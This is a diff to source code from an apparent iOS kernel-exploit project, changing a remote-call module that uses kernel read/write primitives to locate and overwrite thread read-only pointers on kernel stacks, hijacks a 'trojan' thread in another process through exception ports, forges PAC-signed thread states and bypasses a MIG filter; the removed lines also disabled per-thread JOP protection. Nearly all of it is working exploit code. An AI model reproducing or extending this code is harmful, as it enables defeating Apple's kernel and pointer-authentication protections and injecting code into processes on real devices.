@@ -32,7 +32,6 @@
 #import "../../kexploit/offsets.h"
 #import "../../kexploit/kutils.h"
 #import "../../kexploit/xpaci.h"
-#import "../../kexploit/terminus_bridge.h"
 #import "../../utils/process.h"
 
 extern bool gIsPACSupported;
@@ -648,124 +647,6 @@ static void reap_dead_port_names_if_needed(const char *reason)
     (void)reap_dead_port_names(reason);
 }
 
-#define TH_IN_MACH_EXCEPTION_BIT 0x8000U
-#define ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT 0x1U
-
-static bool rc_disable_user_jop(uint64_t threadAddr)
-{
-    if (!terminus_is_active() || off_thread_machine_flags == 0) {
-        return true;
-    }
-    if (!threadAddr || !is_kaddr_valid(threadAddr)) {
-        return false;
-    }
-    uint64_t q = kread64(threadAddr + off_thread_machine_flags);
-    uint32_t flags = (uint32_t)q;
-    if (flags & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) {
-        return true;
-    }
-    if (terminus_has_socket_carrier()) {
-        kwrite32(threadAddr + off_thread_machine_flags, flags | ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
-    } else {
-        uint64_t desired = (1ULL << 32) | (uint64_t)(flags | ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
-        terminus_kmax64(threadAddr + off_thread_machine_flags, desired);
-    }
-    uint32_t readback = kread32(threadAddr + off_thread_machine_flags);
-    bool ok = (readback & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0;
-    RC_DIAG("disable_user_jop thread=0x%llx flags=0x%x->0x%x ok=%d",
-            (unsigned long long)threadAddr, flags, readback, (int)ok);
-    return ok;
-}
-
-static bool rc_patch_tro_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetTro)
-{
-    if (!terminus_is_active() || terminus_has_socket_carrier()) {
-        kwrite64(slot, targetTro);
-        return true;
-    }
-    if (terminus_kmax64(slot, dummyTro - 1) != 0) {
-        RC_DIAG("tro-slot canary failed slot=0x%llx", (unsigned long long)slot);
-        return false;
-    }
-    int wr = (targetTro > dummyTro)
-        ? terminus_kmax64(slot, targetTro)
-        : terminus_kwrite64_exact(slot, targetTro);
-    if (wr != 0) {
-        terminus_kmax64(slot, dummyTro);
-        RC_DIAG("tro-slot write failed slot=0x%llx r=%d", (unsigned long long)slot, wr);
-        return false;
-    }
-    uint64_t now = kread64(slot);
-    return now == targetTro || terminus_canonicalize_ptr(now) == terminus_canonicalize_ptr(targetTro);
-}
-
-static void rc_prepare_exception_reply(uint64_t threadAddr)
-{
-    if (!terminus_is_active() || !threadAddr || !is_kaddr_valid(threadAddr)) {
-        return;
-    }
-    uint16_t opts = thread_get_options(threadAddr);
-    if (opts & TH_IN_MACH_EXCEPTION_BIT) {
-        thread_set_options(threadAddr, (uint16_t)(opts & ~TH_IN_MACH_EXCEPTION_BIT));
-    }
-}
-
-static uint64_t rc_find_tro_slot_terminus(uint64_t kstack,
-                                          uint64_t kernelSP,
-                                          uint64_t needleTro,
-                                          uint64_t expectMask)
-{
-    uint64_t canonNeedle = terminus_canonicalize_ptr(needleTro);
-    bool (^matchesTro)(uint64_t) = ^bool(uint64_t val) {
-        return val == needleTro || (val != 0 && terminus_canonicalize_ptr(val) == canonNeedle);
-    };
-
-    // 1. Frame walk (24B156 lck_mtx_lock spills x27 at fp - 0x48)
-    uint64_t fp = terminus_canonicalize_ptr(kread64(kstack + 0x50));
-    for (int depth = 0; depth < 20 && is_kaddr_valid(fp) && fp > kernelSP && fp < kstack; depth++) {
-        uint64_t candidate = fp - 0x48ULL;
-        if (is_kaddr_valid(candidate) && matchesTro(kread64(candidate))) {
-            return candidate;
-        }
-        uint64_t nextFP = terminus_canonicalize_ptr(kread64(fp));
-        if (nextFP == fp) break;
-        fp = nextFP;
-    }
-
-    // 2. arm_kernel_saved_state x27 slot
-    if (is_kaddr_valid(kstack + 0x40) && matchesTro(kread64(kstack + 0x40))) {
-        return kstack + 0x40;
-    }
-
-    // 3. 24A94425 / 24A446 stack layout (kernelSP + 0x128)
-    if (is_kaddr_valid(kernelSP + 0x128)) {
-        uint64_t v = kread64(kernelSP + 0x128);
-        if (matchesTro(v)) {
-            if (!expectMask ||
-                kread64(kernelSP + 0x138) == expectMask ||
-                kread64(kernelSP + 0x140) == expectMask) {
-                return kernelSP + 0x128;
-            }
-        }
-    }
-
-    // 4. Bounded 8-byte scan around kernelSP (safe on ANE carriers)
-    uint64_t scanStart = (kernelSP > 0x40) ? (kernelSP - 0x40) : kernelSP;
-    uint64_t scanEnd = kernelSP + 0x240;
-    for (uint64_t addr = scanStart; addr < scanEnd; addr += 8) {
-        if (!is_kaddr_valid(addr)) continue;
-        uint64_t v = kread64(addr);
-        if (matchesTro(v)) {
-            if (!expectMask ||
-                kread64(addr + 0x18) == expectMask ||
-                kread64(addr + 0x10) == expectMask) {
-                return addr;
-            }
-        }
-    }
-    return 0;
-}
-
 bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass) {
     bool success = false;
 
@@ -891,55 +772,45 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
         }
         usleep(100);
 
+        uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
+        if (!is_kaddr_valid(pageBase)) {
+            printf("[%s:%d] invalid helper stack probe page %#llx\n",
+                   __FUNCTION__, __LINE__, pageBase);
+            continue;
+        }
+        char dataBuff[0x1000];
+        memset(dataBuff, 0, 0x1000);
+        kreadbuf(pageBase, &dataBuff, 0x1000);
+
         uint64_t needleVal = g_RC_dummyThreadTro;
-        uint64_t slotAddr = 0;
+        void *match = memmem(dataBuff, 0x1000, &needleVal, sizeof(needleVal));
+        if (!match) {
+            printf("[%s:%d] Couldn't find g_RC_dummyThreadTro\n", __FUNCTION__, __LINE__);
+            continue;
+        }
+        size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
+        uint64_t found = (uint64_t)foundOffset + 0x3000;
+        memset(dataBuff, 0, 0x1000);
 
-        if (terminus_is_active()) {
-            slotAddr = rc_find_tro_slot_terminus(kstack, kernelSP, needleVal, exceptionMask);
-            if (!slotAddr) {
-                printf("[%s:%d] Couldn't find g_RC_dummyThreadTro (Terminus)\n", __FUNCTION__, __LINE__);
-                continue;
-            }
+        bool correctTro = false;
+        uint64_t checkAddr = trunc_page(kernelSP) + found + 0x18ULL;
+        uint64_t checkVal  = kread64(checkAddr);
+
+        uint64_t checkAddr2 = trunc_page(kernelSP) + found + 0x10ULL;   // on iPad 7(arm64)/18.3.2, offsets may be different
+        uint64_t checkVal2  = kread64(checkAddr2);
+
+        if (checkVal == exceptionMask || checkVal2 == exceptionMask) {
+            correctTro = true;
         } else {
-            uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
-            if (!is_kaddr_valid(pageBase)) {
-                printf("[%s:%d] invalid helper stack probe page %#llx\n",
-                       __FUNCTION__, __LINE__, pageBase);
-                continue;
-            }
-            char dataBuff[0x1000];
-            memset(dataBuff, 0, 0x1000);
-            kreadbuf(pageBase, &dataBuff, 0x1000);
-
-            void *match = memmem(dataBuff, 0x1000, &needleVal, sizeof(needleVal));
-            if (!match) {
-                printf("[%s:%d] Couldn't find g_RC_dummyThreadTro\n", __FUNCTION__, __LINE__);
-                continue;
-            }
-            size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
-            uint64_t found = (uint64_t)foundOffset + 0x3000;
-            memset(dataBuff, 0, 0x1000);
-
-            bool correctTro = false;
-            uint64_t checkAddr = trunc_page(kernelSP) + found + 0x18ULL;
-            uint64_t checkVal  = kread64(checkAddr);
-
-            uint64_t checkAddr2 = trunc_page(kernelSP) + found + 0x10ULL;   // on iPad 7(arm64)/18.3.2, offsets may be different
-            uint64_t checkVal2  = kread64(checkAddr2);
-
-            if (checkVal == exceptionMask || checkVal2 == exceptionMask) {
-                correctTro = true;
-            } else {
-                printf("[%s:%d] Wrong tro (%#llx/%#llx != %#llx). Retry...\n",
-                       __FUNCTION__, __LINE__, checkVal, checkVal2, exceptionMask);
-                continue;
-            }
-            if (found && correctTro) {
-                slotAddr = trunc_page(kernelSP) + found;
-            }
+            printf("[%s:%d] Wrong tro (%#llx/%#llx != %#llx). Retry...\n",
+                   __FUNCTION__, __LINE__, checkVal, checkVal2, exceptionMask);
+//            printf("[%s:%d] Wrong tro = 0x%llx (kread64 from 0x%llx, trunc_page(kernelSP) = 0x%llx), Retry...\n", __FUNCTION__, __LINE__, checkVal, checkAddr, trunc_page(kernelSP));
+//            khexdump(trunc_page(kernelSP), 0x4000);
+//            while(1) {};
+            continue;
         }
 
-        if (slotAddr) {
+        if (found && correctTro) {
             if (thread_get_task(currThread) == g_RC_taskAddr) {
                 uint64_t tro = thread_get_t_tro(currThread);
                 if (!is_kaddr_valid(tro)) {
@@ -947,10 +818,9 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
                            __FUNCTION__, __LINE__, tro);
                     continue;
                 }
-                if (rc_patch_tro_slot(slotAddr, g_RC_dummyThreadTro, tro)) {
-                    success = true;
-                    break;
-                }
+                kwrite64(trunc_page(kernelSP) + found, tro);
+                success = true;
+                break;
             } else {
                 printf("[%s:%d] got empty tro, skip writing\n", __FUNCTION__, __LINE__);
             }
@@ -1061,32 +931,24 @@ static bool tro_swap_thread_op(uint64_t targetThread,
         if (!is_kaddr_valid(kernelSP))
             continue;
 
-        uint64_t slotAddr = 0;
-        if (terminus_is_active()) {
-            slotAddr = rc_find_tro_slot_terminus(kstack, kernelSP, needleVal, expectNearby);
-            if (!slotAddr)
-                continue;
-        } else {
-            uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
-            if (!is_kaddr_valid(pageBase))
-                continue;
-            char dataBuff[0x1000];
-            memset(dataBuff, 0, sizeof(dataBuff));
-            kreadbuf(pageBase, dataBuff, sizeof(dataBuff));
+        uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
+        if (!is_kaddr_valid(pageBase))
+            continue;
+        char dataBuff[0x1000];
+        memset(dataBuff, 0, sizeof(dataBuff));
+        kreadbuf(pageBase, dataBuff, sizeof(dataBuff));
 
-            void *match = memmem(dataBuff, sizeof(dataBuff), &needleVal, sizeof(needleVal));
-            if (!match)
-                continue;
-            size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
-            uint64_t found = (uint64_t)foundOffset + 0x3000ULL;
+        void *match = memmem(dataBuff, sizeof(dataBuff), &needleVal, sizeof(needleVal));
+        if (!match)
+            continue;
+        size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
+        uint64_t found = (uint64_t)foundOffset + 0x3000ULL;
 
-            if (expectNearby) {
-                uint64_t v1 = kread64(trunc_page(kernelSP) + found + 0x18ULL);
-                uint64_t v2 = kread64(trunc_page(kernelSP) + found + 0x10ULL);
-                if (v1 != expectNearby && v2 != expectNearby)
-                    continue;
-            }
-            slotAddr = trunc_page(kernelSP) + found;
+        if (expectNearby) {
+            uint64_t v1 = kread64(trunc_page(kernelSP) + found + 0x18ULL);
+            uint64_t v2 = kread64(trunc_page(kernelSP) + found + 0x10ULL);
+            if (v1 != expectNearby && v2 != expectNearby)
+                continue;
         }
 
         if (thread_get_task(targetThread) != g_RC_taskAddr)
@@ -1094,8 +956,7 @@ static bool tro_swap_thread_op(uint64_t targetThread,
         uint64_t tro = thread_get_t_tro(targetThread);
         if (!is_kaddr_valid(tro))
             continue;
-        if (!rc_patch_tro_slot(slotAddr, g_RC_dummyThreadTro, tro))
-            continue;
+        kwrite64(trunc_page(kernelSP) + found, tro);
         success = true;
         RC_DIAG("TRO %s: swapped %#llx", tag ? tag : "op", (unsigned long long)tro);
         break;
@@ -1190,13 +1051,6 @@ static bool park_remote_thread_via_tro_swap(uint64_t targetThread,
 void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint64_t pc, uint64_t lr)
 {
     reap_dead_port_names_if_needed("sign_state");
-
-    if (terminus_is_active() && off_thread_machine_flags != 0) {
-        state->__flags = 0;
-        if (pc) state->__pc = pc;
-        if (lr) state->__lr = lr;
-        return;
-    }
 
     if(gIsPACSupported) {
         uint64_t diver = 0;
@@ -1360,7 +1214,6 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
     exc.threadState.__x[6] = x6;
     exc.threadState.__x[7] = x7;
     sign_state(g_RC_trojanThreadAddr, &exc.threadState, pcAddr, FAKE_LR_TROJAN_CREATOR);
-    rc_prepare_exception_reply(g_RC_trojanThreadAddr);
     reply_with_state(&exc, &exc.threadState);
 
     // Only the cleanup spelling skips the wait here. The temp path runs on the
@@ -1384,7 +1237,6 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
             (unsigned long long)native_strip(exc2.threadState.__lr),
             (unsigned long long)exc2.threadState.__x[0]);
     uint64_t retValue = exc2.threadState.__x[0];
-    rc_prepare_exception_reply(g_RC_trojanThreadAddr);
     reply_with_state(&exc2, &exc2.threadState);
     if (remote_call_should_log_result(name, false))
         printf("[%s:%d] %s func's retValue = 0x%llx(%llu)\n", __FUNCTION__, __LINE__, name, retValue, retValue);
@@ -1505,7 +1357,6 @@ static bool rc_resync_trojan_after_wait2_timeout(const char *name)
     park.__fp    = g_RC_originalState.__fp;
     park.__flags = late.threadState.__flags;
     sign_state(g_RC_trojanThreadAddr, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
-    rc_prepare_exception_reply(g_RC_callThreadAddr);
     reply_with_state(&late, &park);
     RC_DIAG("resync/%s reparked at 0x301 after wait2 timeout", name ?: "?");
     return true;
@@ -1640,7 +1491,6 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         return 0;
     }
     const uint64_t tSignDone = rc_now_us();
-    rc_prepare_exception_reply(g_RC_callThreadAddr);
     reply_with_state(&exc, &exc.threadState);
 
     if (timeout < 0) {
@@ -1701,7 +1551,6 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     }
     uint64_t retValue = exc2.threadState.__x[0];
     // Re-park: reply keeps thread blocked in exception until next hijack.
-    rc_prepare_exception_reply(g_RC_callThreadAddr);
     reply_with_state(&exc2, &exc2.threadState);
     rc_note_call_cost(tCallStart, tW1Done, tSignDone);
     if (remote_call_should_log_result(name, true))
@@ -1728,10 +1577,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
             (unsigned long long)native_strip(state->__pc),
             (unsigned long long)native_strip(state->__lr));
     state->__flags = exc.threadState.__flags;
-    uint64_t restorePC = terminus_is_active() ? native_strip(state->__pc) : state->__pc;
-    uint64_t restoreLR = terminus_is_active() ? native_strip(state->__lr) : state->__lr;
-    sign_state(g_RC_trojanThreadAddr, state, restorePC, restoreLR);
-    rc_prepare_exception_reply(g_RC_trojanThreadAddr);
+    sign_state(g_RC_trojanThreadAddr, state, state->__pc, state->__lr);
     reply_with_state(&exc, state);
     RC_DIAG("restore_trojan_thread reply sent — original thread resumed");
     return true;
@@ -1926,12 +1772,11 @@ static bool rc_try_kill_parked_synthetic_thread(int waitTimeoutMS, int pollAttem
 
     exc.threadState.__x[0] = 0;
     sign_state(g_RC_trojanThreadAddr, &exc.threadState, exitAddr, FAKE_LR_TROJAN);
-    if (!terminus_is_active() && gIsPACSupported &&
+    if (gIsPACSupported &&
         (!exc.threadState.__pc || exc.threadState.__pc == (uint64_t)-1 ||
          !exc.threadState.__lr || exc.threadState.__lr == (uint64_t)-1)) {
         return false;
     }
-    rc_prepare_exception_reply(g_RC_callThreadAddr);
     reply_with_state(&exc, &exc.threadState);
 
     return !rc_synthetic_thread_still_in_target(g_RC_taskAddr, g_RC_callThreadAddr, pollAttempts);
@@ -2531,9 +2376,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         }
 
         if (task == g_RC_taskAddr) {
-            if (!rc_disable_user_jop(currThread)) {
-                RC_DIAG("disable_user_jop failed on thread=0x%llx, skipping", (unsigned long long)currThread);
-            } else if (!set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass)) {
+            if (!set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass)) {
                 printf("[%s:%d] Set exception port on thread:0x%llx failed\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
                 if (!validThreadCount) {
                     printf("[%s:%d] failed on first thread, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
@@ -2660,9 +2503,6 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                 drainHits,
                 (unsigned long long)native_strip(exc2.threadState.__pc),
                 (unsigned long long)native_strip(exc2.threadState.__lr));
-        for (NSNumber *t in g_RC_threadList) {
-            rc_prepare_exception_reply(t.unsignedLongLongValue);
-        }
         reply_with_state(&exc2, &exc2.threadState);
     }
     RC_DIAG("pre-creator drain done hits=%d", drainHits);
@@ -2677,7 +2517,6 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             (unsigned long long)newState.__pc,
             (unsigned long long)newState.__lr,
             (unsigned)newState.__flags);
-    rc_prepare_exception_reply(g_RC_trojanThreadAddr);
     reply_with_state(&exc, &newState);
     RC_DIAG("creator replied — next getpid must consume PC=0x101");
 
@@ -2880,7 +2719,6 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     if(useMigFilterBypass)
         mig_bypass_resume();
 
-    rc_disable_user_jop(g_RC_callThreadAddr);
     if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
         printf("[%s:%d] Failed set exc port on new thread, retrying...\n", __FUNCTION__, __LINE__);
         if (g_RC_dummyThread) pthread_cancel(g_RC_dummyThread);
